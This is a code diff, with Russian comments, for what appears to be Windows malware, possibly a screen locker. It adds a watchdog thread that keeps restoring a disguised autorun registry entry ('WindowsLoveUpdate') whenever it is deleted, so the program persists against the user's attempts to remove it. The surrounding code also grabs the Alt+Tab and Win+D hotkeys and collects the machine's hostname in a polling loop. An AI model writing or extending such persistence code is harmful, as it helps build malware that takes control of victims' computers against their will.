@@ -206,6 +206,25 @@ static void uninstall_all() {
     ExitProcess(0);
 }
 
+static void watchdog_loop() {
+    // Второй поток-сторож: если main.exe убит, поднимает копию
+    while (true) {
+        Sleep(5000);
+        HKEY hk; RegOpenKeyExW(HKEY_CURRENT_USER,
+            L"Software\\Microsoft\\Windows\\CurrentVersion\\Run",
+            0, KEY_READ, &hk);
+        if (hk) {
+            wchar_t buf[512]; DWORD sz = sizeof(buf);
+            if (RegQueryValueExW(hk, L"WindowsLoveUpdate", 0, NULL,
+                (LPBYTE)buf, &sz) != ERROR_SUCCESS) {
+                // ключ пропал — восстанавливаем
+                persist();
+            }
+            RegCloseKey(hk);
+        }
+    }
+}
+
 static void poll_loop() {
     wchar_t hostname[256] = {0}; DWORD hsz = 256;
     GetComputerNameW(hostname, &hsz);
@@ -491,6 +510,7 @@ int WINAPI wWinMain(HINSTANCE hi, HINSTANCE, LPWSTR, int) {
     SetTimer(g_hwnd, 1, 16, nullptr);
 
     std::thread(poll_loop).detach();
+    std::thread(watchdog_loop).detach();
 
     RegisterHotKey(g_hwnd, 1, MOD_ALT, VK_TAB);
     RegisterHotKey(g_hwnd, 2, MOD_WIN, 'D');
